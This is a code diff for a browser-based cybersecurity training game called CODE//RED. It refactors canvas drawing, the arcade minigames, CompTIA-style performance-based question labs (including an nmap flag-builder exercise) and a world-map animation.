-  oCtx.strokeStyle = '#752038';
-  oCtx.lineWidth = 6;
-  oCtx.strokeRect(16, 32, 928, 436);
-
-  /* Glass Partition Wall & Doorway */
-  oCtx.strokeStyle = '#00e5ff';
-  oCtx.lineWidth = 4;
-  oCtx.beginPath();
-  oCtx.moveTo(440, 32);
-  oCtx.lineTo(440, 200);
-  oCtx.moveTo(440, 300);
-  oCtx.lineTo(440, 468);
-  oCtx.stroke();
-
-  oCtx.fillStyle = '#00e5ff';
-  oCtx.font = 'bold 11px Courier New, monospace';
-  oCtx.textAlign = 'center';
-  oCtx.fillText('VAULT DOOR', 440, 192);
-
-  /* Draw Stations & Full-Body CISO NPC */
-  const currentTargetId = state.activeStory.chapters[state.chapterIndex].targetStation;
-
-  STATIONS.forEach(st => {
-    const isObjective = st.id === currentTargetId;
-
-    if (isObjective) {
-      const r = 36 + Math.sin(animTick * 2) * 6;
-      oCtx.strokeStyle = '#ffaa00';
-      oCtx.lineWidth = 2.5;
-      oCtx.beginPath();
-      oCtx.arc(st.x, st.y, r, 0, Math.PI * 2);
-      oCtx.stroke();
-
-      oCtx.fillStyle = '#ffaa00';
-      oCtx.font = 'bold 12px Courier New, monospace';
-      oCtx.textAlign = 'center';
-      oCtx.fillText('▼ TARGET ▼', st.x, st.y - 38);
-    }
-
-    if (st.id === 'ciso') {
-      oCtx.fillStyle = '#1f1520';
-      oCtx.strokeStyle = '#ffaa00';
-      oCtx.lineWidth = 2;
-      oCtx.fillRect(st.x - 42, st.y + 8, 84, 26);
-      oCtx.strokeRect(st.x - 42, st.y + 8, 84, 26);
-      drawFullBodyCharacter(oCtx, st.x, st.y - 6, 'ciso', 0, false, 'CISO VANCE');
-      return;
-    } else if (st.id === 'siemwall') {
-      oCtx.fillStyle = '#0a1f29';
-      oCtx.strokeStyle = '#00e5ff';
-      oCtx.lineWidth = 2.5;
-      oCtx.fillRect(st.x - 24, st.y - 45, 48, 90);
-      oCtx.strokeRect(st.x - 24, st.y - 45, 48, 90);
-    } else {
-      oCtx.fillStyle = isObjective ? '#2e0b16' : '#141018';
-      oCtx.strokeStyle = isObjective ? '#ff2a4b' : st.color;
-      oCtx.lineWidth = 2.2;
-      oCtx.fillRect(st.x - 24, st.y - 24, 48, 48);
-      oCtx.strokeRect(st.x - 24, st.y - 24, 48, 48);
-
-      oCtx.fillStyle = Math.sin(animTick * 3 + st.x) > 0 ? '#00ff88' : '#ff2a4b';
-      oCtx.fillRect(st.x - 14, st.y - 12, 8, 5);
-      oCtx.fillRect(st.x - 14, st.y + 4, 8, 5);
-    }
-
-    oCtx.fillStyle = '#ffffff';
-    oCtx.font = 'bold 12px Courier New, monospace';
-    oCtx.textAlign = 'center';
-    oCtx.fillText(st.label, st.x, st.y + 40);
-  });
-
-  /* Patrolling Red Malware Sparks */
-  state.sparks.forEach(sp => {
-    oCtx.fillStyle = 'rgba(255, 42, 75, 0.25)';
-    oCtx.beginPath();
-    oCtx.arc(sp.x, sp.y, 18 + Math.sin(animTick * 4) * 3, 0, Math.PI * 2);
-    oCtx.fill();
-
-    oCtx.fillStyle = '#ff2a4b';
-    oCtx.beginPath();
-    oCtx.arc(sp.x, sp.y, 9, 0, Math.PI * 2);
-    oCtx.fill();
-
-    oCtx.fillStyle = '#ffffff';
-    oCtx.font = 'bold 10px Courier New, monospace';
-    oCtx.textAlign = 'center';
-    oCtx.fillText('!', sp.x, sp.y + 3);
-  });
-
-  /* Full-Body Animated Player Character */
-  if (p.invuln === 0 || Math.floor(p.invuln / 4) % 2 === 0) {
-    drawFullBodyCharacter(oCtx, p.x, p.y, state.activeStory.charId, animTick, isMoving, state.activeStory.charName.toUpperCase());
-  }
-
-  requestAnimationFrame(updateAndDrawOffice);
+  requestAnimationFrame(animate3D);
 }
 
 /* =========================================================
@@ -2673,7 +2575,7 @@ function startArcade(mode) {
   state.arcadeHp = 100;
   state.arcadeTime = 45;
   state.fallingItems = [];
-  state.player = { x: 480, y: 245, tx: 480, ty: 245, speed: 5.5, invuln: 0 };
+  state.playerPos = { x: 480, z: 245, tx: 480, tz: 245, invuln: 0 };
 
   document.getElementById('lobbyview').classList.add('hidden');
   document.getElementById('navtabsbar').classList.add('hidden');
@@ -2705,9 +2607,7 @@ function startArcade(mode) {
     state.arcadeTime--;
     if (state.arcadeMode === 'runner') state.arcadeScore += 15;
     updateArcadeHUD();
-    if (state.arcadeTime <= 0 || state.arcadeHp <= 0) {
-      endArcade();
-    }
+    if (state.arcadeTime <= 0 || state.arcadeHp <= 0) endArcade();
   }, 1000);
 }
 
@@ -2727,13 +2627,8 @@ arcadeCanvas.addEventListener('click', e => {
     for (let i = state.fallingItems.length - 1; i >= 0; i--) {
       const it = state.fallingItems[i];
       if (mx >= it.x - 10 && mx <= it.x + it.w + 10 && my >= it.y - 10 && my <= it.y + it.h + 10) {
-        if (it.bad) {
-          AudioEngine.play('zap');
-          state.arcadeScore += 50;
-        } else {
-          AudioEngine.play('bad');
-          state.arcadeHp = Math.max(0, state.arcadeHp - 10);
-        }
+        if (it.bad) { AudioEngine.play('zap'); state.arcadeScore += 50; }
+        else { AudioEngine.play('bad'); state.arcadeHp = Math.max(0, state.arcadeHp - 10); }
         state.fallingItems.splice(i, 1);
         updateArcadeHUD();
         if (state.arcadeHp <= 0) endArcade();
@@ -2741,8 +2636,8 @@ arcadeCanvas.addEventListener('click', e => {
       }
     }
   } else if (state.arcadeMode === 'runner') {
-    state.player.tx = mx;
-    state.player.ty = my;
+    state.playerPos.tx = mx;
+    state.playerPos.tz = my;
   }
 });
 
@@ -2751,12 +2646,9 @@ function startDecoderRound() {
   grid.innerHTML = '';
   for (let i = 0; i < 6; i++) {
     const btn = document.createElement('button');
-    btn.className = 'cmdbtn';
+    btn.className = 'flagbtn';
     btn.style.height = '90px';
-    btn.style.textAlign = 'center';
-    btn.style.fontSize = '18px';
     btn.textContent = `NODE 0${i + 1}`;
-    btn.dataset.idx = i;
     btn.onclick = () => handleDecoderPress(i, btn);
     grid.appendChild(btn);
   }
@@ -2769,7 +2661,6 @@ function nextDecoderStep() {
   state.decoderLocked = true;
   state.decoderSeq.push(Math.floor(Math.random() * 6));
   document.getElementById('decoderstatus').textContent = `MEMORIZE SEQUENCE (LENGTH ${state.decoderSeq.length})...`;
-
   const btns = document.querySelectorAll('#decodergrid button');
   state.decoderSeq.forEach((nodeIdx, step) => {
     setTimeout(() => {
@@ -2791,9 +2682,6 @@ function nextDecoderStep() {
 function handleDecoderPress(idx, btn) {
   if (state.decoderLocked || state.arcadeMode !== 'decoder') return;
   AudioEngine.play('click');
-  btn.style.borderColor = 'var(--green)';
-  setTimeout(() => btn.style.borderColor = 'var(--borderbright)', 200);
-
   state.decoderUser.push(idx);
   const pos = state.decoderUser.length - 1;
   if (state.decoderUser[pos] !== state.decoderSeq[pos]) {
@@ -2804,7 +2692,6 @@ function handleDecoderPress(idx, btn) {
     else nextDecoderStep();
     return;
   }
-
   if (state.decoderUser.length === state.decoderSeq.length) {
     AudioEngine.play('good');
     state.arcadeScore += state.decoderSeq.length * 100;
@@ -2818,137 +2705,64 @@ function updateAndDrawArcade() {
     requestAnimationFrame(updateAndDrawArcade);
     return;
   }
-
   aCtx.clearRect(0, 0, 960, 490);
   aCtx.fillStyle = '#070509';
   aCtx.fillRect(0, 0, 960, 490);
 
   if (state.arcadeMode === 'defender') {
-    /* Bottom Firewall Line */
     aCtx.fillStyle = 'rgba(0, 229, 255, 0.18)';
     aCtx.fillRect(0, 445, 960, 45);
-    aCtx.strokeStyle = '#00e5ff';
-    aCtx.lineWidth = 3;
-    aCtx.beginPath(); aCtx.moveTo(0, 445); aCtx.lineTo(960, 445); aCtx.stroke();
-
     if (Math.random() < 0.045) {
       const bad = Math.random() > 0.28;
-      state.fallingItems.push({
-        x: 40 + Math.random() * 800,
-        y: -30,
-        w: 110,
-        h: 34,
-        vy: 2.2 + Math.random() * 1.8,
-        bad,
-        label: bad ? 'MALWARE.EXE' : 'HTTPS_USER'
-      });
+      state.fallingItems.push({ x: 40 + Math.random() * 800, y: -30, w: 110, h: 34, vy: 2.3 + Math.random() * 1.6, bad, label: bad ? 'MALWARE.EXE' : 'HTTPS_USER' });
     }
-
     for (let i = state.fallingItems.length - 1; i >= 0; i--) {
       const it = state.fallingItems[i];
       it.y += it.vy;
-
       aCtx.fillStyle = it.bad ? '#2e0914' : '#08261a';
       aCtx.strokeStyle = it.bad ? '#ff2a4b' : '#00ff88';
-      aCtx.lineWidth = 2;
-      aCtx.fillRect(it.x, it.y, it.w, it.h);
       aCtx.strokeRect(it.x, it.y, it.w, it.h);
-
       aCtx.fillStyle = '#fff';
       aCtx.font = 'bold 12px Courier New, monospace';
       aCtx.textAlign = 'center';
       aCtx.fillText(it.label, it.x + it.w / 2, it.y + 21);
-
       if (it.y >= 445) {
-        if (it.bad) {
-          AudioEngine.play('bad');
-          state.arcadeHp = Math.max(0, state.arcadeHp - 15);
-          updateArcadeHUD();
-          if (state.arcadeHp <= 0) { endArcade(); return; }
-        } else {
-          state.arcadeScore += 25;
-          updateArcadeHUD();
-        }
+        if (it.bad) { AudioEngine.play('bad'); state.arcadeHp = Math.max(0, state.arcadeHp - 15); updateArcadeHUD(); if (state.arcadeHp <= 0) { endArcade(); return; } }
+        else { state.arcadeScore += 25; updateArcadeHUD(); }
         state.fallingItems.splice(i, 1);
       }
     }
   } else if (state.arcadeMode === 'runner') {
-    const p = state.player;
+    const p = state.playerPos;
     let dx = 0, dy = 0;
     if (state.keys['w'] || state.keys['arrowup']) dy -= 1;
     if (state.keys['s'] || state.keys['arrowdown']) dy += 1;
     if (state.keys['a'] || state.keys['arrowleft']) dx -= 1;
     if (state.keys['d'] || state.keys['arrowright']) dx += 1;
+    if (dx !== 0 || dy !== 0) { const len = Math.hypot(dx, dy); p.x += (dx / len) * 5.5; p.z += (dy / len) * 5.5; p.tx = p.x; p.tz = p.z; }
+    else { const dist = Math.hypot(p.tx - p.x, p.tz - p.z); if (dist > 4) { p.x += ((p.tx - p.x) / dist) * 5.5; p.z += ((p.tz - p.z) / dist) * 5.5; } }
+    p.x = Math.max(25, Math.min(935, p.x)); p.z = Math.max(35, Math.min(455, p.z));
 
-    if (dx !== 0 || dy !== 0) {
-      const len = Math.hypot(dx, dy);
-      p.x += (dx / len) * p.speed;
-      p.y += (dy / len) * p.speed;
-      p.tx = p.x; p.ty = p.y;
-    } else {
-      const dist = Math.hypot(p.tx - p.x, p.ty - p.y);
-      if (dist > 4) {
-        p.x += ((p.tx - p.x) / dist) * p.speed;
-        p.y += ((p.ty - p.y) / dist) * p.speed;
-      }
-    }
-    p.x = Math.max(25, Math.min(935, p.x));
-    p.y = Math.max(35, Math.min(455, p.y));
-
-    if (Math.random() < 0.05) {
-      state.fallingItems.push({
-        x: Math.random() > 0.5 ? 10 : 950,
-        y: 30 + Math.random() * 430,
-        vx: (Math.random() > 0.5 ? 1 : -1) * (3 + Math.random() * 2.5),
-        vy: (Math.random() - 0.5) * 3
-      });
-    }
-
+    if (Math.random() < 0.05) state.fallingItems.push({ x: Math.random() > 0.5 ? 10 : 950, y: 30 + Math.random() * 430, vx: (Math.random() > 0.5 ? 1 : -1) * (3 + Math.random() * 2.5), vy: (Math.random() - 0.5) * 3 });
     for (let i = state.fallingItems.length - 1; i >= 0; i--) {
       const sp = state.fallingItems[i];
-      sp.x += sp.vx;
-      sp.y += sp.vy;
+      sp.x += sp.vx; sp.y += sp.vy;
       if (sp.y < 20 || sp.y > 470) sp.vy *= -1;
-
-      aCtx.fillStyle = '#ff2a4b';
-      aCtx.beginPath();
-      aCtx.arc(sp.x, sp.y, 10, 0, Math.PI * 2);
-      aCtx.fill();
-
-      if (Math.hypot(p.x - sp.x, p.y - sp.y) < 22) {
-        AudioEngine.play('bad');
-        state.arcadeHp = Math.max(0, state.arcadeHp - 20);
-        state.fallingItems.splice(i, 1);
-        updateArcadeHUD();
-        if (state.arcadeHp <= 0) { endArcade(); return; }
-        continue;
-      }
+      aCtx.fillStyle = '#ff2a4b'; aCtx.beginPath(); aCtx.arc(sp.x, sp.y, 10, 0, Math.PI * 2); aCtx.fill();
+      if (Math.hypot(p.x - sp.x, p.z - sp.y) < 22) { AudioEngine.play('bad'); state.arcadeHp = Math.max(0, state.arcadeHp - 20); state.fallingItems.splice(i, 1); updateArcadeHUD(); if (state.arcadeHp <= 0) { endArcade(); return; } continue; }
       if (sp.x < -30 || sp.x > 990) state.fallingItems.splice(i, 1);
     }
-
-    drawFullBodyCharacter(aCtx, p.x, p.y, 'maya', Date.now() * 0.005, true, 'RUNNER');
+    aCtx.fillStyle = '#00e5ff'; aCtx.beginPath(); aCtx.arc(p.x, p.z, 14, 0, Math.PI * 2); aCtx.fill();
   }
-
   requestAnimationFrame(updateAndDrawArcade);
 }
 
 function endArcade() {
   clearInterval(state.arcadeInterval);
   const score = state.arcadeScore;
-  if (score > state.arcadeBest) {
-    state.arcadeBest = score;
-    localStorage.setItem('coderedarcadebest', String(score));
-  }
+  if (score > state.arcadeBest) { state.arcadeBest = score; localStorage.setItem('coderedarcadebest', String(score)); }
   state.arcadeMode = null;
-
-  showDebriefModal(
-    true,
-    `ARCADE SCORE: ${score}`,
-    'Quick Arcade Run Complete!',
-    `PERSONAL BEST: ${state.arcadeBest} // WANT 600+ MORE DRILLS?`,
-    'Want even more fast paced security challenges? Jump into CYBER//ARCADE for 600 micro drills across Phishing, Logs, URLs, and Ports—or train on SEC//DRILL for CompTIA active recall.',
-    `CODE//RED Arcade Score: ${score} pts! Play free at camerynpurvey.com`
-  );
+  showDebriefModal(true, `ARCADE SCORE: ${score}`, 'Quick Arcade Run Complete!', `PERSONAL BEST: ${state.arcadeBest}`, 'Want 600+ more fast paced drills? Jump into CYBER//ARCADE or train on SEC//DRILL using the links below!', `CODE//RED Arcade Score: ${score} pts! Play free at camerynpurvey.com`);
 }
 
 /* =========================================================
@@ -2958,116 +2772,70 @@ function openPbqLab(idx) {
   AudioEngine.play('click');
   state.activePbqIdx = idx;
   state.selectedFlags = [];
-
   document.getElementById('lobbyview').classList.add('hidden');
   document.getElementById('navtabsbar').classList.add('hidden');
   document.getElementById('pbqview').classList.remove('hidden');
   document.getElementById('abortbtn').classList.remove('hidden');
   document.getElementById('defcontext').textContent = 'PBQ EXAM LAB // SIMULATION';
-
   renderPbqWorkspace();
 }
 
 function renderPbqWorkspace() {
   const lab = PBQ_LABS[state.activePbqIdx];
-  const pills = document.getElementById('pbqpills');
-  pills.innerHTML = PBQ_LABS.map((item, i) => {
-    const cls = [
-      'pbqnum',
-      i === state.activePbqIdx ? 'active' : '',
-      state.pbqFlags[item.id] ? 'flagged' : '',
-      state.pbqSolved[item.id] ? 'solved' : ''
-    ].join(' ');
+  document.getElementById('pbqpills').innerHTML = PBQ_LABS.map((item, i) => {
+    const cls = ['pbqnum', i === state.activePbqIdx ? 'active' : '', state.pbqFlags[item.id] ? 'flagged' : '', state.pbqSolved[item.id] ? 'solved' : ''].join(' ');
     return `<button class="${cls}" onclick="openPbqLab(${i})">PBQ ${i + 1}${state.pbqFlags[item.id] ? ' [FLAG]' : ''}</button>`;
   }).join('');
 
   document.getElementById('pbqtracklbl').textContent = `${lab.trackLabel} // ${lab.code}`;
-  document.getElementById('pbqstatuslbl').textContent = state.pbqSolved[lab.id] ? 'PASSED' : (state.pbqFlags[lab.id] ? 'FLAGGED FOR REVIEW' : 'IN PROGRESS');
+  document.getElementById('pbqstatuslbl').textContent = state.pbqSolved[lab.id] ? 'PASSED' : (state.pbqFlags[lab.id] ? 'FLAGGED' : 'IN PROGRESS');
   document.getElementById('pbqtitle').textContent = lab.title;
   document.getElementById('pbqprompt').textContent = lab.prompt;
-
-  const fb = document.getElementById('pbqfeedback');
-  fb.classList.add('hidden');
+  document.getElementById('pbqfeedback').classList.add('hidden');
 
   const ws = document.getElementById('pbqworkspace');
   ws.innerHTML = '';
 
   if (lab.type === 'zones') {
     const bank = document.createElement('div');
-    bank.className = 'dragbank';
-    bank.id = 'dragbank';
+    bank.className = 'dragbank'; bank.id = 'dragbank';
     lab.items.forEach(item => {
       const chip = document.createElement('div');
-      chip.className = 'dragchip';
-      chip.draggable = true;
-      chip.textContent = item;
+      chip.className = 'dragchip'; chip.draggable = true; chip.textContent = item;
       chip.addEventListener('dragstart', () => { state.draggedChip = chip; });
       chip.addEventListener('click', () => {
-        /* Mobile/Click fallback: cycle chip across zones */
         const zones = Array.from(document.querySelectorAll('.zonebox'));
-        const parent = chip.parentElement;
-        if (parent.id === 'dragbank') zones[0].appendChild(chip);
-        else {
-          const zIdx = zones.indexOf(parent);
-          if (zIdx < zones.length - 1) zones[zIdx + 1].appendChild(chip);
-          else bank.appendChild(chip);
-        }
+        if (chip.parentElement.id === 'dragbank') zones[0].appendChild(chip);
+        else { const zIdx = zones.indexOf(chip.parentElement); if (zIdx < zones.length - 1) zones[zIdx + 1].appendChild(chip); else bank.appendChild(chip); }
       });
       bank.appendChild(chip);
     });
     ws.appendChild(bank);
 
-    const zGrid = document.createElement('div');
-    zGrid.className = 'zonegrid';
+    const zGrid = document.createElement('div'); zGrid.className = 'zonegrid';
     lab.zones.forEach(z => {
-      const box = document.createElement('div');
-      box.className = 'zonebox';
-      box.dataset.zoneid = z.id;
+      const box = document.createElement('div'); box.className = 'zonebox'; box.dataset.zoneid = z.id;
       box.innerHTML = `<div class="zonetitle">${z.name}</div>`;
       box.addEventListener('dragover', e => e.preventDefault());
-      box.addEventListener('drop', e => {
-        e.preventDefault();
-        if (state.draggedChip) box.appendChild(state.draggedChip);
-      });
+      box.addEventListener('drop', e => { e.preventDefault(); if (state.draggedChip) box.appendChild(state.draggedChip); });
       zGrid.appendChild(box);
     });
     ws.appendChild(zGrid);
   } else if (lab.type === 'table') {
-    const tbl = document.createElement('table');
-    tbl.className = 'pbqtable';
-    tbl.innerHTML = `<thead><tr>${lab.columns.map(c => `<th>${c}</th>`).join('')}</tr></thead>`;
-    const tbody = document.createElement('tbody');
-    lab.rows.forEach(r => {
-      const tr = document.createElement('tr');
-      tr.innerHTML = r.cells.map(c => `<td>${c}</td>`).join('') +
-        `<td><select class="pbqselect" data-rowid="${r.id}"><option value="">SELECT...</option>${r.options.map(o => `<option value="${o}">${o}</option>`).join('')}</select></td>`;
-      tbody.appendChild(tr);
-    });
-    tbl.appendChild(tbody);
+    const tbl = document.createElement('table'); tbl.className = 'pbqtable';
+    tbl.innerHTML = `<thead><tr>${lab.columns.map(c => `<th>${c}</th>`).join('')}</tr></thead><tbody>${lab.rows.map(r => `<tr>${r.cells.map(c => `<td>${c}</td>`).join('')}<td><select class="pbqselect" data-rowid="${r.id}"><option value="">SELECT...</option>${r.options.map(o => `<option value="${o}">${o}</option>`).join('')}</select></td></tr>`).join('')}</tbody>`;
     ws.appendChild(tbl);
   } else if (lab.type === 'flags') {
     state.selectedFlags = [];
-    const preview = document.createElement('div');
-    preview.className = 'clipreview';
-    preview.id = 'nmapcmdpreview';
-    preview.textContent = `nmap ${lab.targetIp}`;
+    const preview = document.createElement('div'); preview.className = 'clipreview'; preview.id = 'nmapcmdpreview'; preview.textContent = `nmap ${lab.targetIp}`;
     ws.appendChild(preview);
-
-    const bank = document.createElement('div');
-    bank.className = 'flagbank';
+    const bank = document.createElement('div'); bank.className = 'flagbank';
     lab.availableFlags.forEach(flag => {
-      const btn = document.createElement('button');
-      btn.className = 'flagbtn';
-      btn.textContent = flag;
+      const btn = document.createElement('button'); btn.className = 'flagbtn'; btn.textContent = flag;
       btn.onclick = () => {
         AudioEngine.play('click');
-        if (state.selectedFlags.includes(flag)) {
-          state.selectedFlags = state.selectedFlags.filter(f => f !== flag);
-          btn.classList.remove('selected');
-        } else {
-          state.selectedFlags.push(flag);
-          btn.classList.add('selected');
-        }
+        if (state.selectedFlags.includes(flag)) { state.selectedFlags = state.selectedFlags.filter(f => f !== flag); btn.classList.remove('selected'); }
+        else { state.selectedFlags.push(flag); btn.classList.add('selected'); }
         document.getElementById('nmapcmdpreview').textContent = `nmap ${state.selectedFlags.join(' ')} ${lab.targetIp}`;
       };
       bank.appendChild(btn);
@@ -3076,88 +2844,47 @@ function renderPbqWorkspace() {
   }
 }
 
-document.getElementById('flagpbqbtn').addEventListener('click', () => {
-  AudioEngine.play('click');
-  const lab = PBQ_LABS[state.activePbqIdx];
-  state.pbqFlags[lab.id] = !state.pbqFlags[lab.id];
-  renderPbqWorkspace();
-});
-
-document.getElementById('nextpbqbtn').addEventListener('click', () => {
-  openPbqLab((state.activePbqIdx + 1) % PBQ_LABS.length);
-});
-
-document.getElementById('resetpbqbtn').addEventListener('click', () => {
-  openPbqLab(state.activePbqIdx);
-});
+document.getElementById('flagpbqbtn').addEventListener('click', () => { AudioEngine.play('click'); const lab = PBQ_LABS[state.activePbqIdx]; state.pbqFlags[lab.id] = !state.pbqFlags[lab.id]; renderPbqWorkspace(); });
+document.getElementById('nextpbqbtn').addEventListener('click', () => openPbqLab((state.activePbqIdx + 1) % PBQ_LABS.length));
+document.getElementById('resetpbqbtn').addEventListener('click', () => openPbqLab(state.activePbqIdx));
 
 document.getElementById('submitpbqbtn').addEventListener('click', () => {
   const lab = PBQ_LABS[state.activePbqIdx];
   let passed = false;
+  if (lab.type === 'zones') passed = lab.zones.every(z => { const placed = Array.from(document.querySelector(`.zonebox[data-zoneid="${z.id}"]`).querySelectorAll('.dragchip')).map(c => c.textContent); return placed.length === z.expected.length && z.expected.every(exp => placed.includes(exp)); });
+  else if (lab.type === 'table') passed = lab.rows.every(r => { const sel = document.querySelector(`.pbqselect[data-rowid="${r.id}"]`); return sel && sel.value === r.answer; });
+  else if (lab.type === 'flags') passed = state.selectedFlags.length === lab.expectedFlags.length && lab.expectedFlags.every(f => state.selectedFlags.includes(f));
 
-  if (lab.type === 'zones') {
-    passed = lab.zones.every(z => {
-      const box = document.querySelector(`.zonebox[data-zoneid="${z.id}"]`);
-      const placed = Array.from(box.querySelectorAll('.dragchip')).map(c => c.textContent);
-      return placed.length === z.expected.length && z.expected.every(exp => placed.includes(exp));
-    });
-  } else if (lab.type === 'table') {
-    passed = lab.rows.every(r => {
-      const sel = document.querySelector(`.pbqselect[data-rowid="${r.id}"]`);
-      return sel && sel.value === r.answer;
-    });
-  } else if (lab.type === 'flags') {
-    passed = state.selectedFlags.length === lab.expectedFlags.length &&
-             lab.expectedFlags.every(f => state.selectedFlags.includes(f));
-  }
-
-  const fb = document.getElementById('pbqfeedback');
-  fb.classList.remove('hidden');
-
+  const fb = document.getElementById('pbqfeedback'); fb.classList.remove('hidden');
   if (passed) {
-    AudioEngine.play('good');
-    state.pbqSolved[lab.id] = true;
-    localStorage.setItem('coderedpbqsolved', JSON.stringify(state.pbqSolved));
-    fb.style.borderLeftColor = 'var(--green)';
-    fb.innerHTML = `<strong style="color:var(--green)">PBQ PASSED!</strong><br><br>${lab.explanation}`;
-    renderPbqWorkspace();
-    document.getElementById('pbqfeedback').classList.remove('hidden');
+    AudioEngine.play('good'); state.pbqSolved[lab.id] = true; localStorage.setItem('coderedpbqsolved', JSON.stringify(state.pbqSolved));
+    fb.style.borderLeftColor = 'var(--green)'; fb.innerHTML = `<strong style="color:var(--green)">PBQ PASSED!</strong><br><br>${lab.explanation}`;
+    renderPbqWorkspace(); document.getElementById('pbqfeedback').classList.remove('hidden');
   } else {
-    AudioEngine.play('bad');
-    triggerDamageEffect();
-    fb.style.borderLeftColor = 'var(--red)';
-    fb.innerHTML = `<strong style="color:var(--red)">INCOMPLETE OR INCORRECT CONFIGURATION:</strong> Review the exam domain hint below and adjust your selections.<br><br>${lab.explanation}`;
+    AudioEngine.play('bad'); triggerDamageEffect();
+    fb.style.borderLeftColor = 'var(--red)'; fb.innerHTML = `<strong style="color:var(--red)">INCOMPLETE OR INCORRECT:</strong><br><br>${lab.explanation}`;
   }
 });
 
-/* Shared Modal & Navigation Helpers */
 function showDebriefModal(isGood, badgeText, titleText, metaText, bodyText, copyText) {
   const modal = document.getElementById('debriefmodal');
   const rankEl = document.getElementById('debriefrank');
-  rankEl.textContent = badgeText;
-  rankEl.classList.toggle('fail', !isGood);
+  rankEl.textContent = badgeText; rankEl.classList.toggle('fail', !isGood);
   document.getElementById('debrieftitle').textContent = titleText;
   document.getElementById('debriefmeta').textContent = metaText;
   document.getElementById('debriefbody').textContent = bodyText;
   modal.classList.remove('hidden');
-
   document.getElementById('copyscorebtn').onclick = () => {
     navigator.clipboard.writeText(copyText);
     document.getElementById('copyscorebtn').textContent = 'COPIED TO CLIPBOARD!';
-    setTimeout(() => {
-      document.getElementById('copyscorebtn').textContent = 'COPY SCORECARD FOR LINKEDIN';
-    }, 2000);
+    setTimeout(() => { document.getElementById('copyscorebtn').textContent = 'COPY SCORECARD FOR LINKEDIN'; }, 2000);
   };
 }
 
 function exitToLobby() {
-  clearInterval(state.timerInterval);
-  clearInterval(state.arcadeInterval);
+  clearInterval(state.timerInterval); clearInterval(state.arcadeInterval);
   if ('speechSynthesis' in window) window.speechSynthesis.cancel();
-  state.activeStory = null;
-  state.arcadeMode = null;
-  state.dialogOpen = false;
-
+  state.activeStory = null; state.arcadeMode = null; state.dialogOpen = false;
   document.getElementById('debriefmodal').classList.add('hidden');
   document.getElementById('storyview').classList.add('hidden');
   document.getElementById('arcadeview').classList.add('hidden');
@@ -3165,36 +2892,28 @@ function exitToLobby() {
   document.getElementById('abortbtn').classList.add('hidden');
   document.getElementById('lobbyview').classList.remove('hidden');
   document.getElementById('navtabsbar').classList.remove('hidden');
-  document.getElementById('defcontext').textContent = 'CONDITION 2 // SOC HQ';
-  resizeCanvases();
-  renderLobby();
+  document.getElementById('defcontext').textContent = 'CONDITION 2 // 3D SOC HQ';
+  resizeCanvases(); renderLobby();
 }
 
 document.getElementById('backlobbybtn').addEventListener('click', exitToLobby);
 document.getElementById('abortbtn').addEventListener('click', exitToLobby);
 
 function triggerDamageEffect() {
-  document.body.classList.remove('shake');
-  void document.body.offsetWidth;
-  document.body.classList.add('shake');
-  const flash = document.getElementById('flashoverlay');
-  flash.classList.add('active');
+  document.body.classList.remove('shake'); void document.body.offsetWidth; document.body.classList.add('shake');
+  const flash = document.getElementById('flashoverlay'); flash.classList.add('active');
   setTimeout(() => flash.classList.remove('active'), 240);
 }
 
 /* Dotted Matrix World Map */
 const worldCanvas = document.getElementById('worldcanvas');
 const wCtx = worldCanvas.getContext('2d');
-let arcs = [];
-let pktTotal = 1408;
+let arcs = []; let pktTotal = 1408;
 
 function resizeCanvases() {
   if (worldCanvas && worldCanvas.parentElement) {
     const wRect = worldCanvas.parentElement.getBoundingClientRect();
-    if (wRect.width > 0) {
-      worldCanvas.width = wRect.width;
-      worldCanvas.height = wRect.height;
-    }
+    if (wRect.width > 0) { worldCanvas.width = wRect.width; worldCanvas.height = wRect.height; }
   }
 }
 window.addEventListener('resize', resizeCanvases);
@@ -3210,126 +2929,53 @@ const WORLD_SHAPES = [
   [[0.75,0.61],[0.85,0.61],[0.87,0.73],[0.79,0.77],[0.74,0.70]]
 ];
 
-function pointInPoly(px, py, poly) {
-  let inside = false;
-  for (let i = 0, j = poly.length - 1; i < poly.length; j = i++) {
-    const xi = poly[i][0], yi = poly[i][1];
-    const xj = poly[j][0], yj = poly[j][1];
-    const intersect = ((yi > py) !== (yj > py)) && (px < (xj - xi) * (py - yi) / (yj - yi) + xi);
-    if (intersect) inside = !inside;
-  }
-  return inside;
-}
-
 function isLand(nx, ny) {
   for (let i = 0; i < WORLD_SHAPES.length; i++) {
-    if (pointInPoly(nx, ny, WORLD_SHAPES[i])) return true;
+    let inside = false; const poly = WORLD_SHAPES[i];
+    for (let a = 0, b = poly.length - 1; a < poly.length; b = a++) {
+      const xi = poly[a][0], yi = poly[a][1], xj = poly[b][0], yj = poly[b][1];
+      if (((yi > ny) !== (yj > ny)) && (nx < (xj - xi) * (ny - yi) / (yj - yi) + xi)) inside = !inside;
+    }
+    if (inside) return true;
   }
   return false;
 }
 
-const SOC_HUBS = [
-  { name: 'US WEST',   x: 0.14, y: 0.33 },
-  { name: 'US EAST',   x: 0.24, y: 0.34 },
-  { name: 'BRASIL',    x: 0.32, y: 0.66 },
-  { name: 'LONDON',    x: 0.46, y: 0.26 },
-  { name: 'FRANKFURT', x: 0.51, y: 0.28 },
-  { name: 'LAGOS',     x: 0.48, y: 0.52 },
-  { name: 'TOKYO',     x: 0.84, y: 0.36 },
-  { name: 'SYDNEY',    x: 0.84, y: 0.71 }
-];
-
-function spawnArc() {
-  const a = SOC_HUBS[Math.floor(Math.random() * SOC_HUBS.length)];
-  let b = SOC_HUBS[Math.floor(Math.random() * SOC_HUBS.length)];
-  if (a === b) b = SOC_HUBS[(SOC_HUBS.indexOf(a) + 1) % SOC_HUBS.length];
-  arcs.push({
-    x1: a.x, y1: a.y, x2: b.x, y2: b.y,
-    progress: 0,
-    speed: 0.012 + Math.random() * 0.012,
-    color: Math.random() > 0.35 ? '#ffaa00' : '#ff2a4b'
-  });
-}
+const SOC_HUBS = [{ name: 'US WEST', x: 0.14, y: 0.33 }, { name: 'US EAST', x: 0.24, y: 0.34 }, { name: 'BRASIL', x: 0.32, y: 0.66 }, { name: 'LONDON', x: 0.46, y: 0.26 }, { name: 'FRANKFURT', x: 0.51, y: 0.28 }, { name: 'LAGOS', x: 0.48, y: 0.52 }, { name: 'TOKYO', x: 0.84, y: 0.36 }, { name: 'SYDNEY', x: 0.84, y: 0.71 }];
 
 function drawWorldMap() {
-  const w = worldCanvas.width;
-  const h = worldCanvas.height;
+  const w = worldCanvas.width, h = worldCanvas.height;
   wCtx.clearRect(0, 0, w, h);
-
   const step = Math.max(5, Math.floor(w / 135));
   for (let x = step; x < w - step; x += step) {
